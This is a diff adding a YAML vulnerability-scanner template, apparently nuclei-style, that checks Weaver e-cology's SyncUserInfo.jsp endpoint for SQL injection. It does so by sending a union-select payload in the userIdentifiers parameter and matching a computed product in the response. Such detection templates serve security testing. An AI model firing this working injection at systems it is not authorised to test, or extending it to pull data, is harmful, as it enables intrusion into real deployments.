@@ -1,0 +1,22 @@
+id: ecology-syncuserinfo-sqli
+info:
+    name: ecology-syncuserinfo-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://www.weaver.com.cn/
+    tags: xlens-seed,ecology-syncuserinfo-sqli
+variables:
+    r1: '{{rand_int(40000,44800)}}'
+    r2: '{{rand_int(40000,44800)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/mobile/plugin/SyncUserInfo.jsp?userIdentifiers=-1)union(select(3),null,null,null,null,null,str({{r1}}*{{r2}}),null'
+      redirects: true
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(to_string((to_number(r1) * to_number(r2)))))
